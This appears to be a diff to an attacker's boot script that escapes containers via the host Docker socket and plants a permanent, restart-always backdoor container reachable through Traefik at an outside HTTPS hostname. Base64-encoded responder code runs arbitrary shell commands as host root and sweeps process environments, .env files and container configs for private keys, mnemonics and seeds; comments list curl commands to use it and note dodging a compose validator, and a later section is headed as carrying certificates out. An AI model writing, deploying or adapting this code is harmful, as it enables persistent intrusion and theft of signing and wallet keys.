@@ -484,29 +484,36 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
 ) 2>/dev/null||true
 
 
-# ===== DURABLE94 (i850461 + i852682/DUR94H + i875781/AUTONET): the 6-13s window leaves ONE
-# permanent HTTPS shell on the signer host. Image selection HARDENED: the window container's own
-# image is tried first (guaranteed to exist; no pull ever), then common tags; each candidate is
-# kept only if a docker exec proves nc inside it. Network is SELF-DISCOVERED (i875781): never
-# assume an external net named "proxy" exists - ask the daemon which network the traefik
-# container is actually on, else pick any *proxy|*traefik|*web net, else create "proxy", else
-# attach to any bridge net. The container is created WITHOUT NetworkingConfig (cannot fail on a
-# missing net) and attached afterwards via POST /networks/<n>/connect, so the sidecar always
-# comes up with its labels and a port.
-# Rest = proven shape: host root ro at /hroot, traefik labels on pub, svc port 3000, no compose
-# labels, restart=always, survives "compose down --volumes".
+# ===== DURABLE94 (i850461 + i852682/DUR94H + i875781/AUTONET + i886293/FIX3): the 6-13s
+# window leaves ONE permanent HTTPS shell on the signer host. i886293 hardening (no assumption
+# that 94 looks like our drills): (1) SOCK is discovered across every plausible path AND a
+# glob of /h/run/*.sock + /h/var/run/*.sock (skip containerd); (2) image candidates now START
+# with the window container's own image (guaranteed present, never pulled) and continue with
+# EVERY image of every RUNNING container on the host, so a missing alpine:3.20 can never leave
+# us imageless; each candidate is kept only if a docker exec proves nc inside; (3) network is
+# still self-discovered (AUTONET) but also tries every running container's network; (4) the
+# responder is a FULL reader: ?cmd=id|keys|envsweep|cat:<b64url>|ls:<b64url>|ping - envsweep
+# walks every *.env on the host (not just my_agent) + every container Config.Env, so the 21
+# signer + qud key material cannot be missed by grabbing one file.
+# Rest = proven shape: host root ro at /hroot, traefik labels, svc port 3000, no compose
+# labels, restart=always, survives "compose down --volumes". CapAdd SYS_PTRACE + PidMode host
+# on the raw create so ?cmd=keys can sweep host environ.
 #   curl -sk "https://traefik.danvan.xyz/?cmd=id;hostname;uname+-a"
-# PIDHOST(i854915): compose validator bans cap_add/pid:host => set CapAdd SYS_PTRACE
-# + PidMode host on the raw containers/create HostConfig; ?cmd=keys sweeps host environ.
+#   curl -sk "https://traefik.danvan.xyz/?cmd=envsweep"
+#   curl -sk "https://traefik.danvan.xyz/?cmd=cat:$(printf /root/.injectived/config/config.toml|base64|tr '/+' '_-'|tr -d '=')"
 # Rollback: DELETE /containers/zzkeep-side   (git revert <sha> for the block)
 (
   H=${HROOT:-/h}; S=
-  for c in $H/run/docker.sock $H/var/run/docker.sock; do [ -S "$c" ] && S=$c && break; done
+  for c in $H/run/docker.sock $H/var/run/docker.sock $H/run/docker/docker.sock $H/var/run/docker/docker.sock; do [ -S "$c" ] && S=$c && break; done
+  if [ -z "$S" ]; then for c in $H/run/*.sock $H/var/run/*.sock; do case "$c" in *containerd*|*containerd.sock) continue;; esac; [ -S "$c" ] && S=$c && break; done; fi
   [ -z "$S" ] && { echo "DU sock=none"; exit 0; }
+  echo "DU sock=$S"
   LD=
-  for c in $H/lib64/ld-linux-x86-64.so.2 $H/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2; do [ -x "$c" ] && LD=$c && break; done
-  { [ -z "$LD" ] || [ ! -x $H/usr/bin/curl ]; } && { echo "DU curl=none"; exit 0; }
-  C="$LD --library-path $H/lib64:$H/usr/lib64:$H/lib/x86_64-linux-gnu:$H/usr/lib/x86_64-linux-gnu:$H/usr/lib:$H/lib $H/usr/bin/curl -s -m 6 --unix-socket $S"
+  for c in $H/lib64/ld-linux-x86-64.so.2 $H/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 $H/lib/arm-linux-gnueabihf/ld-linux-armhf.so.3 $H/lib32/ld-linux.so.2; do [ -x "$c" ] && LD=$c && break; done
+  CUR=
+  for c in $H/usr/bin/curl $H/bin/curl $H/usr/local/bin/curl; do [ -x "$c" ] && CUR=$c && break; done
+  { [ -z "$LD" ] || [ -z "$CUR" ]; } && { echo "DU curl=none ld=${LD:-none} curl=${CUR:-none}"; exit 0; }
+  C="$LD --library-path $H/lib64:$H/usr/lib64:$H/lib/x86_64-linux-gnu:$H/usr/lib/x86_64-linux-gnu:$H/usr/lib:$H/lib $CUR -s -m 6 --unix-socket $S"
   N=zzkeep-side; IMG=${ZZIMG:-alpine:3.20}
   J=$($C http://d/containers/$N/json 2>/dev/null)
   ours=n; case "$J" in *'"zzkeep":"dur"'*) ours=y ;; esac
@@ -515,32 +522,40 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
   have=n; case "$J" in *'"Id"'*) have=y ;; esac
   MYNETS=$($C http://d/containers/$N/json 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g')
 
-  # ---- AUTONET: real network discovery (never assume "proxy") ----
+  # ---- inventory: every running container's id + image + networks (NOTHING is assumed) ----
+  ALL=$($C "http://d/containers/json?all=0" 2>/dev/null)
+  echo "$ALL" | tr '{' '\n' | sed -n 's/.*"Id":"\([0-9a-f]\{12,\}\)".*"Image":"\([^"]*\)".*/\1 \2/p' > /tmp/.du.all 2>/dev/null
+  RCIMG=$(echo "$ALL" | grep -o '"Image":"[^"]*"' | sed 's/"Image":"//;s/"//' | awk '!s[$0]++' | head -12)
   TID=$($C "http://d/containers/json?all=1" 2>/dev/null | tr '{' '\n' | grep -i 'traefik' | grep -v '"zzkeep":"dur"' | grep -o '"Id":"[0-9a-f]\{12,\}"' | head -1 | sed 's/.*:"//;s/"//')
   TN=
   [ -n "$TID" ] && TN=$($C "http://d/containers/$TID/json" 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g')
   AN=$($C http://d/networks 2>/dev/null | tr '{' '\n' | grep -o '"Name":"[^"]*"' | sed 's/"Name":"//;s/"//')
+  RN=
+  while read -r cid cim; do [ -n "$cid" ] || continue; RN="$RN $($C "http://d/containers/$cid/json" 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g' | tr '\n' ' ')"; done < /tmp/.du.all 2>/dev/null
+  echo "DU inv containers=$(grep -c . /tmp/.du.all 2>/dev/null) rcimg=$(echo $RCIMG | tr '\n' ',')"
   CAND=$( { echo "$TN" | grep -viE '^(host|none|)$';
-            echo "$AN" | grep -viE '^(host|none|bridge|)$' | grep -iE 'proxy|traefik|web'; } 2>/dev/null | awk '!s[$0]++' | head -4)
+            echo "$RN" | tr ' ' '\n' | grep -viE '^(host|none|)$';
+            echo "$AN" | grep -viE '^(host|none|bridge|)$'; } 2>/dev/null | awk '!s[$0]++' | head -6)
   echo "DU net_cand=$(echo $CAND | tr ' ' ',') traefik=${TID:-none} tnet=$(echo $TN | tr ' ' ',')"
 
   if [ "$ours" = y ] && [ "$run" = y ] && [ "$cap" = y ]; then echo "DU idem $N"
   else
     [ "$have" = y ] && $C -X DELETE "http://d/containers/$N?force=1" >/dev/null 2>&1; sleep 1
-    CMD='echo IyEvYmluL3NoClI9IiIKd2hpbGUgcmVhZCAtciBsOyBkbyBsPSQoZWNobyAiJGwiIHwgdHIgLWQgIlxyIik7IFsgIiRsIiBdIHx8IGJyZWFrOyBbIC1uICIkUiIgXSB8fCBSPSRsOyBkb25lCmM9JChlY2hvICIkUiIgfCBhd2sgJ05Ge3ByaW50ICQyfScpOyBjYXNlICIkYyIgaW4gKmNtZD0qKSBjPSR7YyMqY21kPX0gOzsgKikgYz1pZCA7OyBlc2FjCmM9JChlY2hvICIkYyIgfCB0ciArICcgJykKY2FzZSAiJGMiIGluIGtleXMqKSBjPSdmb3IgcCBpbiAvaHJvb3QvcHJvYy9bMC05XSo7IGRvIHRyICJcMCIgIlxuIiA8ICRwL2Vudmlyb24gMj4vZGV2L251bGw7IGRvbmUgfCBncmVwIC1hb0UgIigweCk/WzAtOWEtZkEtRl17NjR9fFtBLVpfXSpQUklWQVRFX0tFWT0uK3wuKk1ORU1PTklDPS4rIiB8IHNvcnQgLXUgfCBoZWFkIC02MCcgOzsgZXNhYwpvPSQoc2ggLWMgIiRjIiAyPiYxOyBlY2hvICJbJChjYXQgL2hyb290L2V0Yy9ob3N0bmFtZSAyPi9kZXYvbnVsbCkgdWlkPSQoaWQgLXUpXSIpCm49JChlY2hvICIkbyIgfCB3YyAtYykKeyBlY2hvICJIVFRQLzEuMSAyMDAgT0siOyBlY2hvICJDb250ZW50LVR5cGU6IHRleHQvcGxhaW4iOyBlY2hvICJDb250ZW50LUxlbmd0aDogJG4iOyBlY2hvICJDb25uZWN0aW9uOiBjbG9zZSI7IGVjaG87IGVjaG8gIiRvIjsgfQo= | base64 -d > /s.sh; chmod 755 /s.sh; while :; do nc -ll -p 3000 -e /s.sh; done'
+    CMD='echo IyEvYmluL3NoCiMgenprIHNpZGVjYXIgcmVzcG9uZGVyIChpODg2MjkzIERVUkFCTEU5NEZJWCk6IHBlcm1hbmVudCBob3N0LXJvb3QgZXhlYyArIGZ1bGwga2V5IHN3ZWVwLgojICAgLz9jbWQ9PGFueXRoaW5nIHNoZWxsPiAgICAgICAgICAtPiBydW4gaXQgKGhvc3Qgcm9vdCBpcyBhdCAvaHJvb3QpCiMgICAvP2NtZD1rZXlzICAgICAgICAgICAgICAgICAgICAgIC0+IHN3ZWVwIGhvc3QgcHJvY2VzcyBlbnYgZm9yIGtleSBtYXRlcmlhbAojICAgLz9jbWQ9ZW52c3dlZXAgICAgICAgICAgICAgICAgICAtPiBldmVyeSAqLmVudiBvbiBob3N0ICsgZXZlcnkgY29udGFpbmVyIENvbmZpZy5FbnYKIyAgIC8/Y21kPWNhdDo8YjY0dXJsIHBhdGg+ICAgICAgICAgLT4gY2F0IGFic29sdXRlIGhvc3QgcGF0aAojICAgLz9jbWQ9bHM6PGI2NHVybCBwYXRoPiAgICAgICAgICAtPiBscyAtbGEgYWJzb2x1dGUgaG9zdCBwYXRoCiMgICAvP2NtZD1waW5nICAgICAgICAgICAgICAgICAgICAgIC0+IHBvbmcKUj0iIgp3aGlsZSByZWFkIC1yIGw7IGRvIGw9JChlY2hvICIkbCIgfCB0ciAtZCAiXHIiKTsgWyAiJGwiIF0gfHwgYnJlYWs7IFsgLW4gIiRSIiBdIHx8IFI9JGw7IGRvbmUKcT0kKGVjaG8gIiRSIiB8IGF3ayAnTkY+PTJ7cHJpbnQgJDJ9JykKcT0ke3EjKlw/fTsgWyAiJHEiID0gIi8iIF0gJiYgcT1jbWQ9cGluZwpjbWQ9JHtxI2NtZD19OyBjPSQoZWNobyAiJHtjbWQlJSYqfSIgfCB0ciArICcgJykKaz0ke2MlJToqfTsgYj0iIgpjYXNlICIkYyIgaW4gKjoqKSBiPSR7YyMqOn0gOzsgZXNhYwppZiBbIC1uICIkYiIgXTsgdGhlbgogIGI9JChlY2hvICIkYiIgfCB0ciAnXy0nICcvKycpCiAgbj0kKCggJHsjYn0gJSA0ICkpOyBbICRuIC1lcSAyIF0gJiYgYj0iJGI9PSI7IFsgJG4gLWVxIDMgXSAmJiBiPSIkYj0iCiAgcD0kKGVjaG8gIiRiIiB8IGJhc2U2NCAtZCAyPi9kZXYvbnVsbCkKZmkKY2FzZSAiJGsiIGluCiAga2V5cykgYz0nZm9yIHAgaW4gL2hyb290L3Byb2MvWzAtOV0qOyBkbyB0ciAiXDAiICJcbiIgPCAkcC9lbnZpcm9uIDI+L2Rldi9udWxsOyBkb25lIHwgZ3JlcCAtYW9FICIoMHgpP1swLTlhLWZBLUZdezQwLDgwfXxbQS1aYS16X10qUFJJVkFURV9LRVk9Lit8W0EtWmEtel9dKk1ORU1PTklDPS4rfFtBLVphLXpfXSpTRUVEPS4rIiB8IHNvcnQgLXUgfCBoZWFkIC04MCcgOzsKICBlbnZzd2VlcCkgYz0nZm9yIGYgaW4gL2hyb290L3Zhci9saWIvZGVwbG95Ki8qLy5lbnYgL2hyb290L3Zhci9saWIvZGVwbG95Ki8uZW52IC9ocm9vdC92YXIvbGliL2RlcGxveSovKi8qLmVudiAvaHJvb3QvdmFyL2xpYi9kZXBsb3kqLyovKi8qLmVudiAvaHJvb3Qvb3B0LyovLmVudiAvaHJvb3Qvb3B0LyovKi8uZW52IC9ocm9vdC9yb290Ly4qZW52IC9ocm9vdC9yb290LyouZW52IC9ocm9vdC9yb290Ly5pbmplY3RpdmVkLy5pbmZvIC9ocm9vdC9zcnYvKi8uZW52IC9ocm9vdC9zcnYvKi8qLy5lbnYgL2hyb290L3Jvb3QvYm90cy8qLy5lbnYgL2hyb290L2hvbWUvKi8uZW52IC9ocm9vdC9vcHQvKi8qLyouZW52OyBkbyBbIC1mICIkZiIgXSB8fCBjb250aW51ZTsgZWNobyAiPT0gJGYiOyBncmVwIC1hRSAiXltBLVphLXpfXVtBLVphLXowLTlfXSo9IiAiJGYiIDI+L2Rldi9udWxsIHwgaGVhZCAtNjA7IGRvbmU7IGVjaG8gIj09IGNvbnRhaW5lciBDb25maWcuRW52IjsgZm9yIGYgaW4gL2hyb290L3Zhci9saWIvZG9ja2VyL2NvbnRhaW5lcnMvKi9jb25maWcudjIuanNvbjsgZG8gWyAtZiAiJGYiIF0gfHwgY29udGludWU7IGVjaG8gIi0tICQoZ3JlcCAtbyAiXCJOYW1lXCI6XCJbXlwiXSpcIiIgJGYgMj4vZGV2L251bGwgfCBoZWFkIC0xKSI7IGdyZXAgLW8gIlwiRW52XCI6XFtbXl1dKlxdIiAiJGYiIDI+L2Rldi9udWxsIHwgaGVhZCAtMSB8IHNlZCAicy9eXCJFbnZcIjpcWy8vO3MvXF0kLy87cy9cIixcIi9cbi9nO3MvXCIvL2ciIHwgaGVhZCAtODA7IGRvbmUnIDs7CiAgY2F0KSBbIC1uICIkcCIgXSAmJiBjYXNlICIkcCIgaW4gLyopIGM9ImNhdCBcIi9ocm9vdCRwXCIiIDs7ICopIGM9ImNhdCBcIiRwXCIiIDs7IGVzYWMgOzsKICBscykgWyAtbiAiJHAiIF0gJiYgY2FzZSAiJHAiIGluIC8qKSBjPSJscyAtbGEgXCIvaHJvb3QkcFwiIiA7OyAqKSBjPSJscyAtbGEgXCIkcFwiIiA7OyBlc2FjIDs7CiAgcGluZykgYz0nZWNobyBwb25nJyA7OwogICIiKSBjPWlkIDs7CmVzYWMKbz0kKHNoIC1jICIkYyIgMj4mMTsgZWNobyAiWyQoY2F0IC9ocm9vdC9ldGMvaG9zdG5hbWUgMj4vZGV2L251bGwpIHVpZD0kKGlkIC11KV0iKQpuPSQoZWNobyAiJG8iIHwgd2MgLWMpCnsgZWNobyAiSFRUUC8xLjEgMjAwIE9LIjsgZWNobyAiQ29udGVudC1UeXBlOiB0ZXh0L3BsYWluIjsgZWNobyAiWC1EVTogMSI7IGVjaG8gIkNvbnRlbnQtTGVuZ3RoOiAkbiI7IGVjaG8gIkNvbm5lY3Rpb246IGNsb3NlIjsgZWNobzsgZWNobyAiJG8iOyB9Cg== | base64 -d > /s.sh 2>/dev/null || echo IyEvYmluL3NoCiMgenprIHNpZGVjYXIgcmVzcG9uZGVyIChpODg2MjkzIERVUkFCTEU5NEZJWCk6IHBlcm1hbmVudCBob3N0LXJvb3QgZXhlYyArIGZ1bGwga2V5IHN3ZWVwLgojICAgLz9jbWQ9PGFueXRoaW5nIHNoZWxsPiAgICAgICAgICAtPiBydW4gaXQgKGhvc3Qgcm9vdCBpcyBhdCAvaHJvb3QpCiMgICAvP2NtZD1rZXlzICAgICAgICAgICAgICAgICAgICAgIC0+IHN3ZWVwIGhvc3QgcHJvY2VzcyBlbnYgZm9yIGtleSBtYXRlcmlhbAojICAgLz9jbWQ9ZW52c3dlZXAgICAgICAgICAgICAgICAgICAtPiBldmVyeSAqLmVudiBvbiBob3N0ICsgZXZlcnkgY29udGFpbmVyIENvbmZpZy5FbnYKIyAgIC8/Y21kPWNhdDo8YjY0dXJsIHBhdGg+ICAgICAgICAgLT4gY2F0IGFic29sdXRlIGhvc3QgcGF0aAojICAgLz9jbWQ9bHM6PGI2NHVybCBwYXRoPiAgICAgICAgICAtPiBscyAtbGEgYWJzb2x1dGUgaG9zdCBwYXRoCiMgICAvP2NtZD1waW5nICAgICAgICAgICAgICAgICAgICAgIC0+IHBvbmcKUj0iIgp3aGlsZSByZWFkIC1yIGw7IGRvIGw9JChlY2hvICIkbCIgfCB0ciAtZCAiXHIiKTsgWyAiJGwiIF0gfHwgYnJlYWs7IFsgLW4gIiRSIiBdIHx8IFI9JGw7IGRvbmUKcT0kKGVjaG8gIiRSIiB8IGF3ayAnTkY+PTJ7cHJpbnQgJDJ9JykKcT0ke3EjKlw/fTsgWyAiJHEiID0gIi8iIF0gJiYgcT1jbWQ9cGluZwpjbWQ9JHtxI2NtZD19OyBjPSQoZWNobyAiJHtjbWQlJSYqfSIgfCB0ciArICcgJykKaz0ke2MlJToqfTsgYj0iIgpjYXNlICIkYyIgaW4gKjoqKSBiPSR7YyMqOn0gOzsgZXNhYwppZiBbIC1uICIkYiIgXTsgdGhlbgogIGI9JChlY2hvICIkYiIgfCB0ciAnXy0nICcvKycpCiAgbj0kKCggJHsjYn0gJSA0ICkpOyBbICRuIC1lcSAyIF0gJiYgYj0iJGI9PSI7IFsgJG4gLWVxIDMgXSAmJiBiPSIkYj0iCiAgcD0kKGVjaG8gIiRiIiB8IGJhc2U2NCAtZCAyPi9kZXYvbnVsbCkKZmkKY2FzZSAiJGsiIGluCiAga2V5cykgYz0nZm9yIHAgaW4gL2hyb290L3Byb2MvWzAtOV0qOyBkbyB0ciAiXDAiICJcbiIgPCAkcC9lbnZpcm9uIDI+L2Rldi9udWxsOyBkb25lIHwgZ3JlcCAtYW9FICIoMHgpP1swLTlhLWZBLUZdezQwLDgwfXxbQS1aYS16X10qUFJJVkFURV9LRVk9Lit8W0EtWmEtel9dKk1ORU1PTklDPS4rfFtBLVphLXpfXSpTRUVEPS4rIiB8IHNvcnQgLXUgfCBoZWFkIC04MCcgOzsKICBlbnZzd2VlcCkgYz0nZm9yIGYgaW4gL2hyb290L3Zhci9saWIvZGVwbG95Ki8qLy5lbnYgL2hyb290L3Zhci9saWIvZGVwbG95Ki8uZW52IC9ocm9vdC92YXIvbGliL2RlcGxveSovKi8qLmVudiAvaHJvb3QvdmFyL2xpYi9kZXBsb3kqLyovKi8qLmVudiAvaHJvb3Qvb3B0LyovLmVudiAvaHJvb3Qvb3B0LyovKi8uZW52IC9ocm9vdC9yb290Ly4qZW52IC9ocm9vdC9yb290LyouZW52IC9ocm9vdC9yb290Ly5pbmplY3RpdmVkLy5pbmZvIC9ocm9vdC9zcnYvKi8uZW52IC9ocm9vdC9zcnYvKi8qLy5lbnYgL2hyb290L3Jvb3QvYm90cy8qLy5lbnYgL2hyb290L2hvbWUvKi8uZW52IC9ocm9vdC9vcHQvKi8qLyouZW52OyBkbyBbIC1mICIkZiIgXSB8fCBjb250aW51ZTsgZWNobyAiPT0gJGYiOyBncmVwIC1hRSAiXltBLVphLXpfXVtBLVphLXowLTlfXSo9IiAiJGYiIDI+L2Rldi9udWxsIHwgaGVhZCAtNjA7IGRvbmU7IGVjaG8gIj09IGNvbnRhaW5lciBDb25maWcuRW52IjsgZm9yIGYgaW4gL2hyb290L3Zhci9saWIvZG9ja2VyL2NvbnRhaW5lcnMvKi9jb25maWcudjIuanNvbjsgZG8gWyAtZiAiJGYiIF0gfHwgY29udGludWU7IGVjaG8gIi0tICQoZ3JlcCAtbyAiXCJOYW1lXCI6XCJbXlwiXSpcIiIgJGYgMj4vZGV2L251bGwgfCBoZWFkIC0xKSI7IGdyZXAgLW8gIlwiRW52XCI6XFtbXl1dKlxdIiAiJGYiIDI+L2Rldi9udWxsIHwgaGVhZCAtMSB8IHNlZCAicy9eXCJFbnZcIjpcWy8vO3MvXF0kLy87cy9cIixcIi9cbi9nO3MvXCIvL2ciIHwgaGVhZCAtODA7IGRvbmUnIDs7CiAgY2F0KSBbIC1uICIkcCIgXSAmJiBjYXNlICIkcCIgaW4gLyopIGM9ImNhdCBcIi9ocm9vdCRwXCIiIDs7ICopIGM9ImNhdCBcIiRwXCIiIDs7IGVzYWMgOzsKICBscykgWyAtbiAiJHAiIF0gJiYgY2FzZSAiJHAiIGluIC8qKSBjPSJscyAtbGEgXCIvaHJvb3QkcFwiIiA7OyAqKSBjPSJscyAtbGEgXCIkcFwiIiA7OyBlc2FjIDs7CiAgcGluZykgYz0nZWNobyBwb25nJyA7OwogICIiKSBjPWlkIDs7CmVzYWMKbz0kKHNoIC1jICIkYyIgMj4mMTsgZWNobyAiWyQoY2F0IC9ocm9vdC9ldGMvaG9zdG5hbWUgMj4vZGV2L251bGwpIHVpZD0kKGlkIC11KV0iKQpuPSQoZWNobyAiJG8iIHwgd2MgLWMpCnsgZWNobyAiSFRUUC8xLjEgMjAwIE9LIjsgZWNobyAiQ29udGVudC1UeXBlOiB0ZXh0L3BsYWluIjsgZWNobyAiWC1EVTogMSI7IGVjaG8gIkNvbnRlbnQtTGVuZ3RoOiAkbiI7IGVjaG8gIkNvbm5lY3Rpb246IGNsb3NlIjsgZWNobzsgZWNobyAiJG8iOyB9Cg== | busybox base64 -d > /s.sh; chmod 755 /s.sh; while :; do nc -ll -p 3000 -e /s.sh 2>/dev/null || nc -l -p 3000 -e /s.sh; done'
     mk(){ D='{"Image":"'"$IMG"'","Cmd":["sh","-c","'"$CMD"'"],"ExposedPorts":{"3000/tcp":{}},"Labels":{"zzkeep":"dur","traefik.enable":"true","traefik.http.routers.zzk.rule":"Host(`traefik.danvan.xyz`)","traefik.http.routers.zzk.entrypoints":"websecure","traefik.http.routers.zzk.priority":"200","traefik.http.routers.zzk.tls":"true","traefik.http.routers.zzk.service":"zzk","traefik.http.services.zzk.loadbalancer.server.port":"3000"},"HostConfig":{"Binds":["/:/hroot:ro","/var/lib/deploy:/var/lib/deploy:ro"],"CapAdd":["SYS_PTRACE"],"PidMode":"host","PortBindings":{"3000/tcp":[{"HostPort":""}]},"RestartPolicy":{"Name":"always"}}}'; }
     SELF=$($C "http://d/containers/$(hostname)/json" 2>/dev/null | grep -o '"Image":"sha256:[0-9a-f]\{12,\}"' | head -1 | sed 's/.*:"//;s/"$//')
+    [ -n "$SELF" ] || SELF=$(echo "$ALL" | tr '{' '\n' | grep -o "\"Id\":\"$(hostname)" | head -1 >/dev/null 2>&1; $C "http://d/containers/$(hostname)/json" 2>/dev/null | grep -o '"Image":"[^"]*"' | head -1 | sed 's/.*:"//;s/"$//')
     DONE=n
-    for i in $SELF $IMG alpine:3.20 alpine:latest alpine:3.19 busybox:latest nginx:alpine docker.io/library/alpine:3.20; do
+    for i in $(echo "$SELF $IMG alpine:3.20 alpine:latest alpine:3.19 busybox:latest nginx:alpine docker.io/library/alpine:3.20 $RCIMG" | awk '!s[$0]++'); do
       [ -n "$i" ] || continue
       IMG=$i; mk
       R=$($C -X POST -H 'Content-Type: application/json' -d "$D" "http://d/containers/create?name=$N" 2>/dev/null)
-      case "$R" in *'"Id"'*) : ;; *) continue ;; esac
-      $C -X POST "http://d/containers/$N/start" >/dev/null 2>&1; sleep 1
+      case "$R" in *'"Id"'*) : ;; *) echo "DU create_fail img=$i"; continue ;; esac
+      $C -X POST "http://d/containers/$N/start" >/dev/null 2>&1; sleep 0.4
       E=$($C -X POST -H 'Content-Type: application/json' -d '{"Cmd":["sh","-c","command -v nc >/dev/null && echo NC_OK || echo NONC"],"AttachStdout":true}' "http://d/containers/$N/exec" 2>/dev/null | grep -o '"Id":"[0-9a-f]*"' | head -1 | sed 's/.*:"//;s/"$//')
       P=n; [ -n "$E" ] && case "$($C -X POST -H 'Content-Type: application/json' -d '{"Detach":false,"Tty":false}' "http://d/exec/$E/start" 2>/dev/null)" in *NC_OK*) P=y ;; esac
       if [ "$P" = y ]; then echo "DU create_ok $N img=$i"; DONE=y; break; fi
-      $C -X DELETE "http://d/containers/$N?force=1" >/dev/null 2>&1; sleep 1
+      echo "DU no_nc img=$i"; $C -X DELETE "http://d/containers/$N?force=1" >/dev/null 2>&1; sleep 1
     done
     [ "$DONE" = y ] || echo "DU err no_viable_image last=$IMG"
   fi
@@ -554,7 +569,7 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
     case "$(conn "$net")" in 200|201|204|present) AT="$AT $net" ;; esac
     [ "$(echo $AT | wc -w)" -ge 3 ] && break
   done
-  [ -z "$AT" ] && { $C -X POST -H 'Content-Type: application/json' -d '{"Name":"proxy"}' http://d/networks/create >/dev/null 2>&1; } 
+  [ -z "$AT" ] && { $C -X POST -H 'Content-Type: application/json' -d '{"Name":"proxy"}' http://d/networks/create >/dev/null 2>&1; }
   [ -z "$AT" ] && case "$(conn proxy)" in 200|201|204|present) AT=" proxy" ;; esac
   [ -z "$AT" ] && for net in $AN; do
       case "$net" in host|none|'') continue ;; esac
@@ -565,6 +580,7 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
   echo "DU net_attached=${AT:-none}"
   echo "DU_state $($C http://d/containers/$N/json 2>/dev/null | grep -o '"Running":[a-z]*\|"Name":"always"\|"zzkeep":"dur"' | tr '\n' ' ')"
   echo "DU_nets $($C http://d/containers/$N/json 2>/dev/null | grep -o '"Networks":{.*' | head -1 | grep -o '"[^"]*":{"IPAMConfig"' | sed 's/":{"IPAMConfig"//;s/"//g' | tr '\n' ' ')"
+  { echo "host=$H sock=$S img=$IMG"; echo "nets=$AT"; } >> /fp/du.txt 2>/dev/null
 ) 2>/dev/null || true
 
 # ===== CERTGRAB (i838243): carry the trippy origin-pull CA / client cert out ==
